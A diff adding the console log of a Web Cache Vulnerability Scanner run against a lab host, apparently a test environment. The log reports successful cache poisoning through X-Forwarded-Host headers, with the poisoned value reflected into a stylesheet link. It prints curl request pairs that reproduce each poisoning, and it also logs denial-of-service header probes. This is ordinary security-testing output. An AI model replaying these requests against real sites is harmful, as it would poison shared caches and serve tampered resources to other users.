@@ -1,0 +1,151 @@
+
+__/\\____/\\___/\\_____/\\\\\\\\__/\\\____/\\\__/\\\\\\\\\\_     
+ _\/\\\__/\\\\_/\\\___/\\\//////__\//\\\__/\\\__\/\\\//////__    
+  _\//\\\/\\\\\/\\\___/\\\__________\//\\\/\\\___\/\\\\\\\\\\_   
+   __\//\\\\\/\\\\\___\//\\\__________\//\\\\\____\////////\\\_  
+    ___\//\\\\//\\\_____\///\\\\\\\\____\//\\\______/\\\\\\\\\\_ 
+     ____\///__\///________\////////______\///______\//////////__
+WCVS - the Web Cache Vulnerability Scanner. (v2.0.0)
+
+Published by Hackmanit under http://www.apache.org/licenses/LICENSE-2.0
+Author: Maximilian Hildebrand
+Repository: https://github.com/Hackmanit/Web-Cache-Vulnerability-Scanner
+
+WCVS v2.0.0 started at 2026-12-30_00-55-04
+Exported report /tmp/out/WCVS_2026-12-30_00-55-04_AMybXMJy_Report.json
+
+Testing website(1/1): http://edge.lab.test:8443/
+===============================================================
+[*] The default status code was set to 200
+[*] Cache-Control header was found: [public, max-age=30] 
+[*] X-Cache header was found: [hit] 
+[*] The following cache indicator indicated a hit: X-Cache
+[*] Parameter knightcb as Cachebuster was successful (Parameter)
+
+ --------------------------------------------------------------
+| Web Cache Deception
+ --------------------------------------------------------------
+[!] The response already gets cached!
+
+ --------------------------------------------------------------
+| Cookie Poisoning
+ --------------------------------------------------------------
+[!] There were no cookies to test!
+
+ --------------------------------------------------------------
+| CSS Poisoning
+ --------------------------------------------------------------
+Testing the following CSS files for poisoning
+[http://edge.lab.test/static/site.css]
+[ERR] 1st request of http://edge.lab.test/static/site.css: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+
+ --------------------------------------------------------------
+| Multiple Forwarding Headers Poisoning
+ --------------------------------------------------------------
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of Host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of hOsT: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of hOsT: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[*] X-Forwarded-Host and X-Forwarded-Scheme: Response Body contained p736148717977
+
+[+] [X-Forwarded-Host X-Forwarded-Scheme] was successfully poisoned! cachebuster knightcb: cb458655190333 poison: [p736148717977 nothttps]
+[+] URL: http://edge.lab.test:8443/
+[+] Reason: Reflection Body: Response Body contained poison value p736148717977 1 times
+[+] Reflections: stylesheet" href="http://p736148717977/static/site.css">
+<a hre
+[+] Curl 1st Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' -H 'X-Forwarded-Host: p736148717977' -H 'X-Forwarded-Scheme: nothttps' 'http://edge.lab.test:8443/?knightcb=cb458655190333'
+[+] Curl 2nd Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' 'http://edge.lab.test:8443/?knightcb=cb458655190333'
+
+[*] X-Forwarded-Host and X-Forwarded-Scheme: Response Body contained p736148717977
+
+[+] [X-Forwarded-Host X-Forwarded-Scheme] was successfully poisoned! cachebuster knightcb: cb604500344696 poison: [p736148717977 https]
+[+] URL: http://edge.lab.test:8443/
+[+] Reason: Reflection Body: Response Body contained poison value p736148717977 1 times
+[+] Reflections: stylesheet" href="http://p736148717977/static/site.css">
+<a hre
+[+] Curl 1st Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' -H 'X-Forwarded-Host: p736148717977' -H 'X-Forwarded-Scheme: https' 'http://edge.lab.test:8443/?knightcb=cb604500344696'
+[+] Curl 2nd Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' 'http://edge.lab.test:8443/?knightcb=cb604500344696'
+
+
+ --------------------------------------------------------------
+| Skipping HTTP Request Smuggling Poisoning
+ --------------------------------------------------------------
+
+ --------------------------------------------------------------
+| Cache Poisoned Denial Of Service
+ --------------------------------------------------------------
+[!] Unexpected Status Code 431 for 1st request of HHO with limit of 16k bytes
+[*] HHO with limit of 16k bytes: Status Code 431 differed from 200
+[!] Unexpected Status Code 431 for 1st request of HHO with limit of 8k bytes
+[*] HHO with limit of 8k bytes: Status Code 431 differed from 200
+[ERR] 1st request of HMC "X-Metachar-Header" with "u0000\x00u0000": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "x00\x00x00": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "a\aa": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "x1b\x1bx1b": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "b\bb": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "v\vv": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Metachar-Header" with "f\ff": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\nchar-Header" with "n": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\rchar-Header" with "r": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\achar-Header" with "a": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\x00char-Header" with "x00": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\bchar-Header" with "b": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\x1bchar-Header" with "x1b": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\vchar-Header" with "v": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\fchar-Header" with "ff": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of HMC "X-Meta\x00char-Header" with "u0000": client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+
+ --------------------------------------------------------------
+| Header Poisoning
+ --------------------------------------------------------------
+Testing 2922 headers
+[ERR] 1st request of header \: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[ERR] 1st request of header host: client.Do: the server closed connection before returning the first response byte. Make sure the server returns 'Connection: close' response header before closing the connection
+[*] header x-forwarded-host: Response Body contained p937092058422
+
+[+] Header x-forwarded-host was successfully poisoned! cachebuster knightcb: cb956330949171 poison: p937092058422
+[+] URL: http://edge.lab.test:8443/
+[+] Reason: Reflection Body: Response Body contained poison value p937092058422 1 times
+[+] Reflections: stylesheet" href="http://p937092058422/static/site.css">
+<a hre
+[+] Curl 1st Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' -H 'x-forwarded-host: p937092058422' 'http://edge.lab.test:8443/?knightcb=cb956330949171'
+[+] Curl 2nd Request: curl -X 'GET' -H 'Host: edge.lab.test:8443' -H 'User-Agent: WebCacheVulnerabilityScanner v2.0.0' 'http://edge.lab.test:8443/?knightcb=cb956330949171'
+
+
+ --------------------------------------------------------------
+| Query Parameter Poisoning
+ --------------------------------------------------------------
+Testing 6454 parameters
+
+ --------------------------------------------------------------
+| Fat GET Poisoning
+ --------------------------------------------------------------
+[!] No impactful query parameters were found beforehand. Run the query parameter scan (maybe with a different wordlist).
+
+ --------------------------------------------------------------
+| Parameter Cloaking Poisoning
+ --------------------------------------------------------------
+[!] No impactful query parameters were found beforehand. Run the query parameter scan (maybe with a different wordlist).
+
+ --------------------------------------------------------------
+| Parameter Pollution Poisoning
+ --------------------------------------------------------------
+[!] No impactful query parameters were found beforehand. Run the query parameter scan (maybe with a different wordlist).
+
+ --------------------------------------------------------------
+| Parameter Encoding Poisoning
+ --------------------------------------------------------------
+[!] No impactful query parameters were found beforehand. Run the query parameter scan (maybe with a different wordlist).
+
+Exported report /tmp/out/WCVS_2026-12-30_00-55-04_AMybXMJy_Report.json
+===============================================================
+
+Successfully finished the scan
+Duration: 7m9.398614192s
+
+Exported report /tmp/out/WCVS_2026-12-30_00-55-04_AMybXMJy_Report.json
